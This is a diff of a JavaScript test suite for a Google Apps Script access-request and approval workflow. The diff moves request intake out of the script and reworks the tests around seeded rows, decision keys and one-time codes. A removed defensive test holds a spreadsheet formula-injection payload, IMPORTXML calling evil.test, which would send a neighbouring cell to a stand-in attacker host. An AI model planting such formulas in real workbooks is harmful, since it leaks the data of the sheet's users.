@@ -4,6 +4,7 @@
    stops buying the moment a cell changes, and that the four reasons a refusal
    can have stay distinguishable. */
 import fs from 'fs';
+import crypto from 'crypto';
 import { ROOT, PAGE } from './paths.mjs';
 const src = fs.readFileSync(ROOT+'tools/vault-access.gs','utf8');
 
@@ -247,6 +248,13 @@ const signIn = email => {
 };
 let ok = true;
 const check = (l,c) => { if(!c) ok=false; console.log((c?'  PASS  ':'  FAIL  ')+l); };
+/* This script no longer takes requests (the fx-vault-access function does). A row already in the sheet is
+   made the way the script used to make it, and its decision key comes back. */
+const seed = (name, email, organisation = '') => {
+  const key = crypto.randomUUID();
+  REQ.rows.push([new Date(), name, email.toLowerCase(), organisation, 'pending', '', '', '', '', key]);
+  return key;
+};
 const statusCell = (email, v) => {
   const r = REQ.rows.find(x => String(x[2]).toLowerCase() === email);
   r[4] = v; return r;
@@ -254,26 +262,21 @@ const statusCell = (email, v) => {
 
 m.setUp();
 
-console.log('asking for access');
-check('a request is accepted',
-  call({action:'request',name:'Dr Lim',email:'lim@clinic.my',organisation:'Clinic',consent:true}).ok === true);
-check('it lands in the sheet as pending',
+console.log('requests are not taken here any more');
+check('request is an unknown action',
+  call({action:'request',name:'Dr Lim',email:'lim@clinic.my',organisation:'Clinic',consent:true}).error === 'unknown action'
+  && REQ.rows.length === 1);
+check('and so is status', call({action:'status',email:'lim@clinic.my'}).error === 'unknown action');
+seed('Dr Lim','lim@clinic.my','Clinic');
+check('a row the function-era admin left in the sheet is pending',
   REQ.rows.length === 2 && String(REQ.rows[1][4]) === 'pending');
-check('asking twice does not make a second row',
-  call({action:'request',name:'Dr Lim',email:'LIM@clinic.my',organisation:'',consent:true}).already === true
-  && REQ.rows.length === 2);
-
-console.log('\nwhat it refuses to accept');
-check('no name',      call({action:'request',name:'',email:'a@b.com',consent:true}).ok === false);
-check('bad email',    call({action:'request',name:'X',email:'not-an-email',consent:true}).ok === false);
-check('no consent',   call({action:'request',name:'X',email:'x@y.com',consent:false}).ok === false);
 check('unknown action', call({action:'whatever'}).ok === false);
 
 console.log('\nbefore approval, nothing is readable');
 check('no token at all',        call({action:'data',token:''}).reason === 'unknown');
 check('a made-up token',        call({action:'data',token:'tok-999'}).reason === 'unknown');
-check('status says pending',    call({action:'status',email:'lim@clinic.my'}).status === 'pending');
-check('an address nobody knows',call({action:'status',email:'who@nowhere.com'}).status === 'none');
+check('a code for a pending address says pending, and sends nothing', call({action:'code',email:'lim@clinic.my'}).status === 'pending' && !codeOf());
+check('an address nobody knows',call({action:'code',email:'who@nowhere.com'}).status === 'none');
 
 console.log('\napproving in the sheet, then sending');
 statusCell('lim@clinic.my','approved');
@@ -349,7 +352,7 @@ check('a second device signing in gets the same token, so one row is one door',
       second.ok === true && second.token === TOKEN, second);
 
 console.log('\na send that bounces does not mark the row as sent');
-call({action:'request',name:'Bad',email:'bounce@nowhere.com',organisation:'',consent:true});
+seed('Bad','bounce@nowhere.com');
 statusCell('bounce@nowhere.com','approved');
 const before = links().length;
 const r2 = m.sendApprovals();
@@ -363,29 +366,7 @@ const g = JSON.parse(m.doGet());
 check('ok', g.ok === true);
 check('carries no report data', !JSON.stringify(g).includes('INB/'));
 
-console.log('\nyou are told when somebody asks');
-const nBefore = notices().length;
-call({action:'request',name:'Nurul A',email:'nurul@hosp.my',organisation:'Hosp KL',consent:true});
-check('a notice goes out',        notices().length === nBefore + 1);
-const notice = notices()[notices().length-1];
-check('it names the person',      /Nurul A/.test(notice.htmlBody));
-check('and their address',        /nurul@hosp\.my/.test(notice.htmlBody));
-check('and their organisation',   /Hosp KL/.test(notice.htmlBody));
-check('it links to the workbook', notice.htmlBody.includes('docs.google.com/spreadsheets/d/'));
-check('it carries no token',      !/#vault=/.test(notice.htmlBody));
-check('it tells the admin that the reports open from the portal, by the tick under Members',
-      /Approving here does not open the reports by itself/.test(notice.htmlBody) && /May open Test reports and claims/.test(notice.htmlBody));
-check('asking again does not notify again',
-      (call({action:'request',name:'Nurul A',email:'nurul@hosp.my',consent:true}),
-       notices().length === nBefore + 1));
-
-console.log('\na notice that will not send must not lose the request');
-MAIL_BREAK = OWNER;
-const rowsBefore = REQ.rows.length;
-const rq = call({action:'request',name:'Tan',email:'tan@x.my',organisation:'',consent:true});
-MAIL_BREAK = null;
-check('the visitor still gets ok',  rq.ok === true);
-check('and the row is still written', REQ.rows.length === rowsBefore + 1);
+seed('Tan','tan@x.my');
 
 console.log('\napproving is one cell: the edit trigger');
 statusCell('tan@x.my','approved');
@@ -407,7 +388,7 @@ check('a malformed event is survived, not thrown',
       (m.onSheetEdit(undefined), m.onSheetEdit({}), true));
 
 console.log('\ntwo runs at once must not issue two keys');
-call({action:'request',name:'Race',email:'race@x.my',organisation:'',consent:true});
+seed('Race','race@x.my');
 statusCell('race@x.my','approved');
 const held = LockService.getScriptLock(); held.tryLock(1);   /* another run has it */
 L = links().length;
@@ -425,23 +406,17 @@ check('installing again does not stack them',
       (m.installTriggers(), TRIGGERS.length === 2));
 check('and they can be taken away', (m.removeTriggers(), TRIGGERS.length === 0));
 
-console.log('\ndeciding from the notice itself');
+console.log('\ndeciding from the page a notice button opens');
 const keyOf = email => String(REQ.rows.find(x => String(x[2]).toLowerCase() === email)[9] || '');
-call({action:'request',name:'Siti <b>R</b>',email:'siti@derm.my',organisation:'Derm KL',consent:true});
-const K = keyOf('siti@derm.my');
-const notice2 = notices()[notices().length-1];
-check('the row carries a decision key',   /^[0-9a-f-]{36}$/i.test(K));
-check('the notice offers Approve',        notice2.htmlBody.includes('do=approve'));
-check('and Decline',                      notice2.htmlBody.includes('do=decline'));
-check('both carry that row key',
-      !!K && (notice2.htmlBody.match(new RegExp('k=' + K, 'g')) || []).length === 2);
-check('the visitor name is escaped in it', !/<b>R<\/b>/.test(notice2.htmlBody));
+const K = seed('Siti <b>R</b>','siti@derm.my','Derm KL');
+check('the row carries a decision key',   /^[0-9a-f-]{36}$/i.test(K) && keyOf('siti@derm.my') === K);
 
 console.log('\nopening a button link decides nothing on its own');
 const before2 = links().length;
 const pg = m.doGet({ parameter: { k: K, do: 'approve' } });
 check('a page is drawn, not JSON',   /Approve this request\?/.test(pg));
 check('it says who it is about',     /siti@derm\.my/.test(pg));
+check('the visitor name is escaped in it', !/<b>R<\/b>/.test(pg));
 check('the status is untouched',     REQ.rows.find(x=>x[2]==='siti@derm.my')[4] === 'pending');
 check('and no link was mailed',      links().length === before2);
 
@@ -480,8 +455,7 @@ check('and one mail went out',    links().length === before3 + 1);
 check('to the person, not to you', links()[links().length-1].to === 'siti@derm.my');
 
 console.log('\ndeclining');
-call({action:'request',name:'Nope',email:'nope@x.my',organisation:'',consent:true});
-const K2 = keyOf('nope@x.my');
+const K2 = seed('Nope','nope@x.my');
 const before4 = links().length;
 const said2 = m.decideFromPage(K2, 'decline');
 check('it says declined',       /Declined/.test(said2));
@@ -494,19 +468,6 @@ REQ.rows[0] = REQ.rows[0].slice(0, 9);
 m.setUp();
 check('the header row is ten wide again', REQ.rows[0].length === 10);
 check('and the last one is the key',      REQ.rows[0][9] === 'key');
-
-console.log('\nwhat a stranger types cannot become a formula in the workbook');
-/* =IMPORTXML(...) in a name field is not text once the workbook is opened: it
-   runs, as us, and can send a neighbouring cell to whoever wrote it. */
-call({action:'request', name:'=IMPORTXML("https://evil.test/?"&B2,"//a")',
-      email:'formula@clinic.my', organisation:'@SUM(A1:A9)', consent:true});
-const row = REQ.rows.find(x => String(x[2]) === 'formula@clinic.my');
-check('a name that starts with = is stored as text', row && String(row[1]).charAt(0) === "'", row && row[1]);
-check('...and so is an organisation that starts with @', row && String(row[2 - 1 + 2]).charAt(0) === "'", row && row[3]);
-check('an ordinary name is left exactly as it was',
-  REQ.rows.some(x => String(x[1]) === 'Dr Lim'), REQ.rows.map(x=>x[1]));
-check('an address that would be a formula is refused outright',
-  call({action:'request', name:'X', email:'=cmd@evil.test', consent:true}).ok === false);
 
 /* ------------------------------------------------------- the one-time code
    The mailed link is per-browser: it lands wherever the mail was opened, which
@@ -673,7 +634,7 @@ console.log('\nthe pack-shot book id comes from Script Properties');
 console.log('\nwhat a failure tells the caller');
 {
   REFUSE_OPEN.add(BOOK_ID);
-  const e = call({action:'status', email:'someone@fx-test.invalid'});
+  const e = call({action:'code', email:'someone@fx-test.invalid'});
   check('a script failure names no workbook and repeats nothing Google said', e.ok === false && e.error === 'script error', e);
   REFUSE_OPEN.delete(BOOK_ID);
 }
